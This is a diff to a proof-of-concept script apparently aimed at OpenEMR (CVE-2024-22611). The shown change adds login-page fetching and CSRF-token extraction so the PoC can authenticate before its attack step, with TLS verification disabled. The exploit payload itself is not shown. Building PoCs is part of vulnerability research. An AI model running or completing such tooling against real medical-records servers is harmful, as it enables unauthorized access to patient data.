@@ -1,0 +1,30 @@
+--- a/poc.py
++++ b/poc.py
+@@ -81,8 +83,26 @@ def main():
+     sess = requests.Session()
+     sess.headers["User-Agent"] = "AMENDER-PoC/CVE-2024-22611"
+ 
++    # First fetch login page to get session cookie and CSRF token
++    login_page_url = base + LOGIN_PAGE + "?site=" + args.site
++    try:
++        login_page_resp = sess.get(login_page_url, timeout=30, verify=False)
++    except requests.RequestException as exc:
++        sys.stderr.write("[PoC] ERROR: could not fetch login page: %s\n" % exc)
++        sys.exit(3)
++
++    # Extract CSRF token if present (OpenEMR 7.0.x requires it)
++    csrf_match = re.search(r'name=["\']csrf_token_form["\'][^>]*value=["\']([^"\']+)["\']', login_page_resp.text)
++    if not csrf_match:
++        csrf_match = re.search(r'value=["\']([^"\']+)["\'][^>]*name=["\']csrf_token_form["\']', login_page_resp.text)
++    csrf_token = csrf_match.group(1) if csrf_match else ""
++
++    login_data = build_login_data(args.user, password)
++    if csrf_token:
++        login_data["csrf_token_form"] = csrf_token
++
+     login_url = base + AUTH_PATH + "?auth=login&site=" + args.site
+     try:
+         sess.post(
+             login_url,
+-            data=build_login_data(args.user, password),
++            data=login_data,
